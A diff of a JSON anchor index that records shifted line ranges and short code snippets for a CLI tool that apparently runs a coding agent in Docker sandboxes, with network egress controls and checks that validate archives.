    "start": "async carryOut(script, { maxBytes }) {",
    "end": ");"
   },
-  "cli/src/deep-scan/docker-driver.mjs:358-360": {
+  "cli/src/deep-scan/docker-driver.mjs:469-471": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "{ maxOutput: maxBytes },",
    "end": "if (r.truncated) return { error: `it is larger than ${maxBytes / 1024 ** 3} GiB` };"
   },
-  "cli/src/deep-scan/docker-driver.mjs:369-375": {
+  "cli/src/deep-scan/docker-driver.mjs:480-486": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "/**",
    "end": "must(await docker([\"rm\", \"--force\", name]), \"removing the setup container\");"
   },
-  "cli/src/deep-scan/docker-driver.mjs:369-376": {
+  "cli/src/deep-scan/docker-driver.mjs:480-487": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "/**",
    "end": "await runSandbox(\"starting the agent's container\");"
   },
-  "cli/src/deep-scan/docker-driver.mjs:369-378": {
+  "cli/src/deep-scan/docker-driver.mjs:480-489": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "/**",
    "end": "},"
   },
-  "cli/src/deep-scan/docker-driver.mjs:375": {
+  "cli/src/deep-scan/docker-driver.mjs:486": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "must(await docker([\"rm\", \"--force\", name]), \"removing the setup container\");"
   },
-  "cli/src/deep-scan/docker-driver.mjs:377": {
+  "cli/src/deep-scan/docker-driver.mjs:488": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "await onAlone(network, \"its network\");"
   },
-  "cli/src/deep-scan/docker-driver.mjs:381-388": {
+  "cli/src/deep-scan/docker-driver.mjs:492-499": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "async openSetupEgress(registries) {",
    "end": "},"
   },
-  "cli/src/deep-scan/docker-driver.mjs:486-493": {
+  "cli/src/deep-scan/docker-driver.mjs:597-604": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "async close() {",
    "end": "},"
   },
-  "cli/src/deep-scan/lifecycle.mjs:293-296": {
+  "cli/src/deep-scan/lifecycle.mjs:299-302": {
    "file": "cli/src/deep-scan/lifecycle.mjs",
    "start": "// 4. The setup phase: no agent, no model credential, egress only to the",
    "end": "const egress = await driver.openSetupEgress(steps.registries);"
   },
-  "cli/src/deep-scan/model-proxy.mjs:32-34": {
+  "cli/src/deep-scan/lifecycle.mjs:71-88": {
+   "file": "cli/src/deep-scan/lifecycle.mjs",
+   "start": "/**",
+   "end": "}"
+  },
+  "cli/src/deep-scan/model-proxy.mjs:33-37": {
    "file": "cli/src/deep-scan/model-proxy.mjs",
    "start": "* tests pass another. `callerKey`, when given, is the only value accepted",
-   "end": "* the launcher always gives one."
+   "end": "* on the list)."
   },
-  "cli/src/deep-scan/sandbox-run.mjs:146-153": {
+  "cli/src/deep-scan/sandbox-run.mjs:158-165": {
    "file": "cli/src/deep-scan/sandbox-run.mjs",
    "start": "export async function cutNetwork(driver, out) {",
    "end": "}"
   },
-  "cli/src/deep-scan/sandbox-run.mjs:173-203": {
+  "cli/src/deep-scan/sandbox-run.mjs:185-216": {
    "file": "cli/src/deep-scan/sandbox-run.mjs",
    "start": "export async function openModelRoute({",
    "end": "return { callerKey, route, proxy };"
@@ -4324,26 +4333,26 @@ The setup container is removed with every process in it; environment variables s
    "start": "/** The Claude Code version every sandbox runs, pinned. */",
    "end": "const VERSION = \"2.1.328\";"
   },
-  "cli/src/harness/claude-code.mjs:156": {
+  "cli/src/harness/claude-code.mjs:157": {
    "file": "cli/src/harness/claude-code.mjs",
    "start": "ANTHROPIC_BASE_URL: proxyUrl,"
   },
-  "cli/src/harness/claude-code.mjs:179-212": {
+  "cli/src/harness/claude-code.mjs:180-214": {
    "file": "cli/src/harness/claude-code.mjs",
    "start": "launch: {",
    "end": "},"
   },
-  "cli/src/harness/claude-code.mjs:207-208": {
+  "cli/src/harness/claude-code.mjs:209-210": {
    "file": "cli/src/harness/claude-code.mjs",
    "start": "env: [",
    "end": "`${credential.env}=${credential.placeholder}`,"
   },
-  "cli/src/harness/claude-code.mjs:216-221": {
+  "cli/src/harness/claude-code.mjs:218-223": {
    "file": "cli/src/harness/claude-code.mjs",
    "start": "checkoutConfig: [",
    "end": "],"
   },
-  "cli/src/harness/claude-code.mjs:222-229": {
+  "cli/src/harness/claude-code.mjs:224-231": {
    "file": "cli/src/harness/claude-code.mjs",
    "start": "instructionFiles: [",
    "end": "],"
@@ -4356,32 +4365,32 @@ The setup container is removed with every process in it; environment variables s
    "file": "cli/src/harness/claude-code.mjs",
    "start": "export const WEB_TOOLS = Object.freeze([\"WebFetch\", \"WebSearch\"]);"
   },
-  "cli/src/stage.mjs:1064-1088": {
+  "cli/src/stage.mjs:1067-1091": {
    "file": "cli/src/stage.mjs",
    "start": "const file = fixed?.report",
    "end": "}"
   },
-  "cli/src/stage.mjs:1064-1118": {
+  "cli/src/stage.mjs:1067-1121": {
    "file": "cli/src/stage.mjs",
    "start": "const file = fixed?.report",
    "end": "if (stopped) return STOPPED_EXIT;"
   },
-  "cli/src/stage.mjs:1089-1091": {
+  "cli/src/stage.mjs:1092-1094": {
    "file": "cli/src/stage.mjs",
    "start": "const bundle = definition.WRITES_BUNDLE",
    "end": ": (fixed?.patch ?? null);"
   },
-  "cli/src/stage.mjs:1104-1118": {
+  "cli/src/stage.mjs:1107-1121": {
    "file": "cli/src/stage.mjs",
    "start": "if (bundle) writeFileSync(files[\"--bundle\"], bundle, { mode: 0o600, flag: \"wx\" });",
    "end": "if (stopped) return STOPPED_EXIT;"
   },
-  "cli/src/stage.mjs:1215-1239": {
+  "cli/src/stage.mjs:1218-1242": {
    "file": "cli/src/stage.mjs",
    "start": "async function seedRepository({ driver, definition, commit, seed, sandbox, out }) {",
    "end": "}"
   },
-  "cli/src/stage.mjs:1245-1269": {
+  "cli/src/stage.mjs:1248-1272": {
    "file": "cli/src/stage.mjs",
    "start": "async function copyBundle({ driver, definition, commit, task, publicLog }) {",
    "end": "}"
@@ -4401,124 +4410,124 @@ The setup container is removed with every process in it; environment variables s
    "start": "const repository = openRepository({ runner, cwd });",
    "end": "if (definition.WRITES_BUNDLE || fixPass) seed = await seedPack(copy);"
   },
-  "cli/src/stage.mjs:604-613": {
+  "cli/src/stage.mjs:605-614": {
    "file": "cli/src/stage.mjs",
    "start": "/** Why a run with a GitHub token in `env` is refused, or null. */",
    "end": "}"
   },
-  "cli/src/stage.mjs:694-720": {
+  "cli/src/stage.mjs:696-722": {
    "file": "cli/src/stage.mjs",
    "start": "async ({ driver, clocks }) => {",
    "end": ");"
   },
-  "cli/src/stage.mjs:723-731": {
+  "cli/src/stage.mjs:725-733": {
    "file": "cli/src/stage.mjs",
    "start": "/**",
    "end": "*/"
   },
-  "cli/src/stage.mjs:783-789": {
+  "cli/src/stage.mjs:785-791": {
    "file": "cli/src/stage.mjs",
    "start": "out(`Sandbox: starting ${driver.container}.`);",
    "end": ");"
   },
-  "cli/src/stage.mjs:783-790": {
+  "cli/src/stage.mjs:785-792": {
    "file": "cli/src/stage.mjs",
    "start": "out(`Sandbox: starting ${driver.container}.`);",
    "end": "if (seed) await seedRepository({ driver, definition, commit, seed, sandbox, out });"
   },
-  "cli/src/stage.mjs:783-807": {
+  "cli/src/stage.mjs:785-809": {
    "file": "cli/src/stage.mjs",
    "start": "out(`Sandbox: starting ${driver.container}.`);",
    "end": "await driver.renew();"
   },
-  "cli/src/stage.mjs:790": {
+  "cli/src/stage.mjs:792": {
    "file": "cli/src/stage.mjs",
    "start": "if (seed) await seedRepository({ driver, definition, commit, seed, sandbox, out });"
   },
-  "cli/src/stage.mjs:791-795": {
+  "cli/src/stage.mjs:793-797": {
    "file": "cli/src/stage.mjs",
    "start": "if (sandbox.setup === null) {",
    "end": "}"
   },
-  "cli/src/stage.mjs:796-797": {
+  "cli/src/stage.mjs:798-799": {
    "file": "cli/src/stage.mjs",
    "start": "const egress = await driver.openSetupEgress(steps.registries);",
    "end": "out(`Setup: running setup_commands in a setup container of their own; ${egress.note}.`);"
   },
-  "cli/src/stage.mjs:798-804": {
+  "cli/src/stage.mjs:800-806": {
    "file": "cli/src/stage.mjs",
    "start": "await runCommands({",
    "end": "});"
   },
-  "cli/src/stage.mjs:802": {
+  "cli/src/stage.mjs:804": {
    "file": "cli/src/stage.mjs",
    "start": "env: [...egress.env, \"CI=true\"],"
   },
-  "cli/src/stage.mjs:806": {
+  "cli/src/stage.mjs:808": {
    "file": "cli/src/stage.mjs",
    "start": "await cut();"
   },
-  "cli/src/stage.mjs:807": {
+  "cli/src/stage.mjs:809": {
    "file": "cli/src/stage.mjs",
    "start": "await driver.renew();"
   },
-  "cli/src/stage.mjs:807-818": {
+  "cli/src/stage.mjs:809-820": {
    "file": "cli/src/stage.mjs",
    "start": "await driver.renew();",
    "end": "if (installAgent) await driver.installAgent(out);"
   },
-  "cli/src/stage.mjs:808-810": {
+  "cli/src/stage.mjs:810-812": {
    "file": "cli/src/stage.mjs",
    "start": "out(",
    "end": ");"
   },
-  "cli/src/stage.mjs:811": {
+  "cli/src/stage.mjs:813": {
    "file": "cli/src/stage.mjs",
    "start": "await driver.copyIn(carried, \"carrying setup's files over\");"
   },
-  "cli/src/stage.mjs:811-817": {
+  "cli/src/stage.mjs:813-819": {
    "file": "cli/src/stage.mjs",
    "start": "await driver.copyIn(carried, \"carrying setup's files over\");",
    "end": "if (seed) await seedRepository({ driver, definition, commit, seed, sandbox, out });"
   },
-  "cli/src/stage.mjs:812": {
+  "cli/src/stage.mjs:814": {
    "file": "cli/src/stage.mjs",
    "start": "await restoreCheckout({ driver, shape, workspace, root: definition.WORKSPACE });"
   },
-  "cli/src/stage.mjs:812-816": {
+  "cli/src/stage.mjs:814-818": {
    "file": "cli/src/stage.mjs",
    "start": "await restoreCheckout({ driver, shape, workspace, root: definition.WORKSPACE });",
    "end": ");"
   },
-  "cli/src/stage.mjs:817": {
+  "cli/src/stage.mjs:819": {
    "file": "cli/src/stage.mjs",
    "start": "if (seed) await seedRepository({ driver, definition, commit, seed, sandbox, out });"
   },
-  "cli/src/stage.mjs:873-921": {
+  "cli/src/stage.mjs:875-924": {
    "file": "cli/src/stage.mjs",
    "start": "await buildSandbox({",
    "end": ");"
   },
-  "cli/src/stage.mjs:888-907": {
+  "cli/src/stage.mjs:890-910": {
    "file": "cli/src/stage.mjs",
    "start": "const hosts = egressHosts(shape);",
    "end": ");"
   },
-  "cli/src/stage.mjs:909-921": {
+  "cli/src/stage.mjs:912-924": {
    "file": "cli/src/stage.mjs",
    "start": "const names = inputs.map((input) => input.name);",
    "end": ");"
   },
-  "cli/src/stage.mjs:918": {
+  "cli/src/stage.mjs:921": {
    "file": "cli/src/stage.mjs",
    "start": "...inputs.map(({ name, data }) => ({ path: `${definition.IN_DIR.slice(1)}/${name}`, data })),"
   },
-  "cli/src/stage.mjs:927-966": {
+  "cli/src/stage.mjs:930-969": {
    "file": "cli/src/stage.mjs",
    "start": "const planFor = (briefPath) =>",
    "end": ");"
   },
-  "cli/src/stage.mjs:993-999": {
+  "cli/src/stage.mjs:996-1002": {
    "file": "cli/src/stage.mjs",
    "start": "// The Stage is over: no route out is left open while anything comes out.",
    "end": ");"
@@ -4594,32 +4603,32 @@ The setup container is removed with every process in it; environment variables s
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const PATH = /^(\\/[A-Za-z0-9._@+-]+)+$/;"
   },
-  "cli/src/stage/implement/carry.mjs:105-116": {
+  "cli/src/stage/implement/carry.mjs:106-117": {
    "file": "cli/src/stage/implement/carry.mjs",
-   "start": "export function setupPathsOf(text = \"\") {",
+   "start": "export function setupPathsOf(text = \"\", name = \"--setup-paths\") {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:105-127": {
+  "cli/src/stage/implement/carry.mjs:106-128": {
    "file": "cli/src/stage/implement/carry.mjs",
-   "start": "export function setupPathsOf(text = \"\") {",
+   "start": "export function setupPathsOf(text = \"\", name = \"--setup-paths\") {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:117-122": {
+  "cli/src/stage/implement/carry.mjs:118-123": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const refused = refusedBy(path);",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:125-126": {
+  "cli/src/stage/implement/carry.mjs:126-127": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const kept = [...new Set(paths)].sort();",
    "end": "return { paths: kept.filter((p) => !kept.some((q) => q !== p && within(p, q))) };"
   },
-  "cli/src/stage/implement/carry.mjs:137-150": {
+  "cli/src/stage/implement/carry.mjs:138-151": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "export function carryScript(paths) {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:148": {
+  "cli/src/stage/implement/carry.mjs:149": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "'exec tar -c -f - --exclude=workspace/.git \"$@\"',"
   },
@@ -4628,65 +4637,65 @@ The setup container is removed with every process in it; environment variables s
    "start": "export const REFUSED_PATHS = Object.freeze([",
    "end": "]);"
   },
-  "cli/src/stage/implement/carry.mjs:227-308": {
+  "cli/src/stage/implement/carry.mjs:228-309": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "export function checkCarry(archive, paths) {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:241": {
+  "cli/src/stage/implement/carry.mjs:242": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (octal(h, 148, 8) !== checksumOf(h)) return fail(\"a header's checksum is wrong\");"
   },
-  "cli/src/stage/implement/carry.mjs:242-244": {
+  "cli/src/stage/implement/carry.mjs:243-245": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (h[124] & 0x80) return fail(\"an entry is too large\");",
    "end": "if (Number.isNaN(size)) return fail(\"a header's size is not a number\");"
   },
-  "cli/src/stage/implement/carry.mjs:254-256": {
+  "cli/src/stage/implement/carry.mjs:255-257": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (\"size\" in pax || Object.keys(pax).some((k) => k.startsWith(\"GNU.sparse\"))) {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:288-290": {
+  "cli/src/stage/implement/carry.mjs:289-291": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (!name || name.startsWith(\"/\") || parts.some((p) => p === \"\" || p === \".\" || p === \"..\")) {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:291-294": {
+  "cli/src/stage/implement/carry.mjs:292-295": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const root = roots.find((r) => within(name, r));",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:291-295": {
+  "cli/src/stage/implement/carry.mjs:292-296": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const root = roots.find((r) => within(name, r));",
    "end": "if (within(name, \"workspace/.git\")) return fail(\"an entry lies in the workspace's .git/\");"
   },
-  "cli/src/stage/implement/carry.mjs:295": {
+  "cli/src/stage/implement/carry.mjs:296": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (within(name, \"workspace/.git\")) return fail(\"an entry lies in the workspace's .git/\");"
   },
-  "cli/src/stage/implement/carry.mjs:296-299": {
+  "cli/src/stage/implement/carry.mjs:297-300": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "for (let i = 1; i \u003c= parts.length; i++) {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:300-301": {
+  "cli/src/stage/implement/carry.mjs:301-302": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (type === \"1\") {",
    "end": "if (!files.has(target)) return fail(`a hard link names no earlier file: /${name}`);"
   },
-  "cli/src/stage/implement/carry.mjs:302-308": {
+  "cli/src/stage/implement/carry.mjs:303-309": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "} else if (type === \"2\") {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:309-314": {
+  "cli/src/stage/implement/carry.mjs:310-315": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const mode = octal(h, 100, 8);",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:318": {
+  "cli/src/stage/implement/carry.mjs:319": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (!reached.has(\"workspace\")) return fail(\"the archive holds no workspace\");"
   },
